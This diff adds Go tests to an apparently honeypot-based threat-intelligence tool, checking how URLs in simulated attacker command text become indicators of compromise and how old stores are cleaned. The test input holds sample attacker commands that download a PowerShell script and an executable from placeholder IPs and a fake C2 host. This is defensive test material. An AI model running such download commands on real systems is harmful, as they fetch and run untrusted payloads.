@@ -128,6 +128,69 @@ func TestIOCShareDrops(t *testing.T) {
 	}
 }
 
+// A URL is recorded as its origin and as its path without user info, query and fragment, unless it
+// holds a secret issued to the session or names the world; the feed reports such a path.
+func TestURLPathIOCs(t *testing.T) {
+	s, _ := intelServer(t)
+	a, _ := s.T.Resolve(nil, "ua:x|192.0.2.68")
+	secret := s.T.Issue(a, "ssh", "bwpadmin@bwp-db01")
+	w := s.P.world
+	host := strings.ToLower(w.Hosts[0].Hostname)
+	text := "curl -s 'http://203.0.113.80/ps/ball_b64.ps1?t=1#x' -o b.ps1; wget http://u:p@198.51.100.70:8080/file/agent.exe; " +
+		"curl http://www." + w.Domain + "/a/b; curl http://203.0.113.71/k/" + secret + "/x; curl http://203.0.113.72/up/" + host + "/d"
+	s.textIntel(a, "web", "process", text, true)
+	c := s.T.IOC
+	c.mu.Lock()
+	var urls []string
+	for _, o := range c.obs {
+		if o.Kind == "url" {
+			urls = append(urls, o.Value)
+		}
+	}
+	c.mu.Unlock()
+	for _, v := range []string{"http://203.0.113.80/", "http://203.0.113.80/ps/ball_b64.ps1", "http://198.51.100.70:8080/file/agent.exe"} {
+		if !slices.Contains(urls, v) {
+			t.Errorf("no URL %s: %q", v, urls)
+		}
+	}
+	for _, v := range urls {
+		if strings.ContainsAny(v, "?#@") || strings.Contains(v, "/a/b") || strings.Contains(v, secret) || strings.Contains(v, host) {
+			t.Errorf("URL %s", v)
+		}
+	}
+	// the feed reports a path; not one with user info or a query, nor one that names the world
+	for v, want := range map[string]bool{
+		"http://c2.labrea-test-relay.net/ps/ball_b64.ps1": true,
+		"http://c2.labrea-test-relay.net/a?b=1":           false,
+		"http://u:p@c2.labrea-test-relay.net/a":           false,
+		"http://c2.labrea-test-relay.net/up/" + host:      false,
+	} {
+		if _, ok := c.reportable(&Observable{Kind: "url", Value: v, Services: []string{"web"}, Note: "n"}, 2, nil, true); ok != want {
+			t.Errorf("reportable(%s) = %v", v, ok)
+		}
+	}
+}
+
+// URLs with a path that an older store holds leave it when it loads, once; origins stay.
+func TestCleanURLPaths(t *testing.T) {
+	when := time.Date(2026, 12, 20, 1, 19, 22, 0, time.UTC)
+	url := func(v string) *Observable {
+		return &Observable{Kind: "url", Value: v, First: when, Last: when, Count: 1, Services: []string{"payload"}, Advs: []string{"x"}, Note: "n", Src: "x"}
+	}
+	path := writeStore(t, []*Observable{url("http://203.0.113.5/"), url("http://203.0.113.5/a/b")}, map[string]*advIOC{"x": {Stage: 2, Last: when}}, "victim-lists")
+	c, err := LoadIOCs(path, nil)
+	if err != nil || len(c.obs) != 1 || c.obs["url\x00http://203.0.113.5/"] == nil || !slices.Contains(c.cleaned, "url-paths") {
+		t.Fatalf("%v: %d observables, cleaned %q", err, len(c.obs), c.cleaned)
+	}
+	c.See("url", "http://203.0.113.5/c/d", "payload", "x", "", "", "n")
+	if err := c.Save(); err != nil {
+		t.Fatal(err)
+	}
+	if d, err := LoadIOCs(path, nil); err != nil || d.obs["url\x00http://203.0.113.5/c/d"] == nil {
+		t.Fatalf("reloaded: %v", err)
+	}
+}
+
 // writeStore writes a store file of observables and adversaries, as an older La Brea did (no
 // cleanups recorded unless cleaned is given).
 func writeStore(t *testing.T, obs []*Observable, advs map[string]*advIOC, cleaned ...string) string {
